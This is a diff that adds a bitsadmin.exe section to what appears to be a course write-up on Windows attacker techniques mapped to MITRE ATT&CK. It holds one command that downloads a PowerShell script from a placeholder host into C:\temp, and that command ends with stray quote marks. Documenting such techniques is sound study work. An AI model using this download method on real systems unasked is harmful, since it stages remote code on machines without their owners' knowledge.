@@ -363,3 +363,11 @@ PowerShell is a legitimate Windows scripting and automation environment. The com
 
 **T1059.001 — PowerShell**
 
+<h2> 6 - bitsadmin.exe </h2>
+<img width="1289" height="201" alt="image" src="https://github.com/user-attachments/assets/6a4cddf2-0c5d-442d-a6ce-ad3de8c9c1c5" />
+<img width="755" height="417" alt="image" src="https://github.com/user-attachments/assets/110c3b63-45ad-47e9-af86-c8281d91b58a" />
+
+```cmd
+bitsadmin /transfer myDownloadJob /download /priority normal http://example.com C:\temp\sec335_test_lavalette.ps1'"
+```
+
